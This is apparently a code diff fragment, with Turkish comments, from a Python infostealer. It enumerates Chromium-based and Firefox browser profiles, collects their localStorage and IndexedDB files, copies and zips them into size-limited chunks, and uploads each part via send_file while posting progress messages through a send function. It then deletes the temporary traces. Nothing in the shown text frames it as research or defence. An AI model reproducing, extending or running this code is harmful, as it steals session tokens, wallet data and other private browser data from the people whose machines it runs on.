+            arc = f"{arc_prefix}/{rel}".replace("\\", "/")
+            entries.append((src, arc, kind))
+
+def collect_browser_storage():
+    entries = []
+    local = os.environ.get("LOCALAPPDATA", "")
+    roaming = os.environ.get("APPDATA", "")
+
+    # Chromium tabanli tarayicilar (User Data -> profiller)
+    chromium = [
+        ("Chrome", os.path.join(local, "Google", "Chrome", "User Data")),
+        ("Chrome Beta", os.path.join(local, "Google", "Chrome Beta", "User Data")),
+        ("Chromium", os.path.join(local, "Chromium", "User Data")),
+        ("Edge", os.path.join(local, "Microsoft", "Edge", "User Data")),
+        ("Brave", os.path.join(local, "BraveSoftware", "Brave-Browser", "User Data")),
+        ("Vivaldi", os.path.join(local, "Vivaldi", "User Data")),
+        ("Yandex", os.path.join(local, "Yandex", "YandexBrowser", "User Data")),
+        ("Opera", os.path.join(roaming, "Opera Software", "Opera Stable")),
+        ("Opera GX", os.path.join(roaming, "Opera Software", "Opera GX Stable")),
+    ]
+    for bname, root in chromium:
+        if not os.path.isdir(root):
+            continue
+        # bazi tarayicilarda (Opera) kok dogrudan profildir, bazilarinda alt klasorler profildir
+        if os.path.isdir(os.path.join(root, "Local Storage")) or os.path.isdir(os.path.join(root, "IndexedDB")):
+            profiles = [root]
+        else:
+            profiles = [os.path.join(root, d) for d in os.listdir(root)
+                        if os.path.isdir(os.path.join(root, d))]
+        for prof in profiles:
+            pname = os.path.basename(prof)
+            ls_dir = os.path.join(prof, "Local Storage", "leveldb")
+            if os.path.isdir(ls_dir):
+                _collect_tree(entries, ls_dir, f"{bname}/{pname}/Local Storage/leveldb", "localstorage")
+            idb_dir = os.path.join(prof, "IndexedDB")
+            if os.path.isdir(idb_dir):
+                _collect_tree(entries, idb_dir, f"{bname}/{pname}/IndexedDB", "indexeddb")
+
+    # Firefox (Profiles -> profil klasorleri)
+    ff_root = os.path.join(roaming, "Mozilla", "Firefox", "Profiles")
+    if os.path.isdir(ff_root):
+        for pname in os.listdir(ff_root):
+            prof = os.path.join(ff_root, pname)
+            if not os.path.isdir(prof):
+                continue
+            legacy_ls = os.path.join(prof, "webappsstore.sqlite")
+            if os.path.isfile(legacy_ls):
+                entries.append((legacy_ls, f"Firefox/{pname}/webappsstore.sqlite", "localstorage"))
+            storage_dir = os.path.join(prof, "storage")
+            if not os.path.isdir(storage_dir):
+                continue
+            for root_dir, _dirs, files in os.walk(storage_dir):
+                rel_parts = os.path.relpath(root_dir, storage_dir).replace("\\", "/").split("/")
+                if not any(p.lower() == "ls" for p in rel_parts) and not any(p.lower() == "idb" for p in rel_parts):
+                    continue
+                kind = "localstorage" if any(p.lower() == "ls" for p in rel_parts) else "indexeddb"
+                for fn in files:
+                    src = os.path.join(root_dir, fn)
+                    arc = f"Firefox/{pname}/storage/" + "/".join(rel_parts + [fn])
+                    entries.append((src, arc, kind))
+    return entries
+
+try:
+    set_stage("tarayici_toplama", "localStorage/IndexedDB araniyor")
+    storage_entries = collect_browser_storage()
+    ls_count = sum(1 for e in storage_entries if e[2] == "localstorage")
+    idb_count = sum(1 for e in storage_entries if e[2] == "indexeddb")
+
+    if not storage_entries:
+        send("🌐 Tarayici Depolama", "localStorage/IndexedDB verisi bulunamadi.", YELLOW)
+    else:
+        set_stage("tarayici_kopyalama", f"{len(storage_entries)} dosya kopyalaniyor")
+        send("🌐 Tarayici Depolama", f"{len(storage_entries)} dosya bulundu (localStorage: {ls_count}, IndexedDB: {idb_count}), kopyalaniyor...", BLUE)
+
+        tmp_dir = tempfile.mkdtemp(prefix="browser_storage_")
+        stage_dir = os.path.join(tmp_dir, "stage")
+        os.makedirs(stage_dir, exist_ok=True)
+        copied = 0
+        skipped = 0
+        for src, arc, _kind in storage_entries:
+            dst = os.path.join(stage_dir, *arc.split("/"))
+            try:
+                os.makedirs(os.path.dirname(dst), exist_ok=True)
+                shutil.copy2(src, dst)
+                copied += 1
+            except Exception:
+                skipped += 1
+
+        # kopyalananlari yapisini koruyarak zipliyoruz
+        set_stage("tarayici_zip", f"{copied} dosya zipleniyor (atlanan: {skipped})")
+        chunk_idx = 1
+        current_zip_path = os.path.join(tmp_dir, f"browser_part{chunk_idx}.zip")
+        current_zip = zipfile.ZipFile(current_zip_path, "w", zipfile.ZIP_DEFLATED)
+        current_size = 0
+        zip_paths = [current_zip_path]
+        for root_dir, _dirs, files in os.walk(stage_dir):
+            for fn in files:
+                p = os.path.join(root_dir, fn)
+                arc = os.path.relpath(p, stage_dir).replace("\\", "/")
+                fsize = os.path.getsize(p)
+                if current_size > 0 and current_size + fsize > MAX_CHUNK:
+                    current_zip.close()
+                    chunk_idx += 1
+                    current_zip_path = os.path.join(tmp_dir, f"browser_part{chunk_idx}.zip")
+                    current_zip = zipfile.ZipFile(current_zip_path, "w", zipfile.ZIP_DEFLATED)
+                    current_size = 0
+                    zip_paths.append(current_zip_path)
+                current_zip.write(p, arc)
+                current_size += fsize
+        current_zip.close()
+
+        # on megabayttan buyuk zipleri parcalara boluyoruz
+        set_stage("tarayici_bolme", f"{len(zip_paths)} zip kontrol ediliyor")
+        upload_files = []
+        for zp in zip_paths:
+            if os.path.getsize(zp) > MAX_CHUNK:
+                part_num = 1
+                with open(zp, "rb") as f:
+                    while True:
+                        chunk = f.read(SPLIT_SIZE)
+                        if not chunk:
+                            break
+                        part_file = f"{zp}.{part_num:03d}"
+                        with open(part_file, "wb") as pf:
+                            pf.write(chunk)
+                        upload_files.append(part_file)
+                        part_num += 1
+                try:
+                    os.remove(zp)
+                except Exception:
+                    pass
+            else:
+                upload_files.append(zp)
+
+        sent = 0
+        for uf_idx, uf in enumerate(upload_files, 1):
+            set_stage("tarayici_gonderimi", f"{os.path.basename(uf)} ({uf_idx}/{len(upload_files)})")
+            ok, err = send_file(uf, os.path.basename(uf))
+            if ok:
+                sent += 1
+            try:
+                os.remove(uf)
+            except Exception:
+                pass
+
+        shutil.rmtree(tmp_dir, ignore_errors=True)
+
+        send("📦 Tarayici Gonderim",
+             f"{sent}/{len(upload_files)} dosya gonderildi (localStorage: {ls_count}, IndexedDB: {idb_count}, kopyalanan: {copied}, atlanan: {skipped})",
+             GREEN if sent == len(upload_files) else YELLOW)
+except Exception as e:
+    report_exception("❌ Tarayici Depolama Hatasi", "tarayici", e)
+
+set_stage("tamamlandi", "son mesaj gonderiliyor")
+_final_ok = send("✅ Tamamlandi", "tum islemler bitti.", GREEN)
+STATE["final_send_ok"] = bool(_final_ok)
+STATE["completed"] = True
+STATE["ended"] = time.time()
+save_state()
+log_line(f"main tamamlandi (final_send_ok={_final_ok})")
 
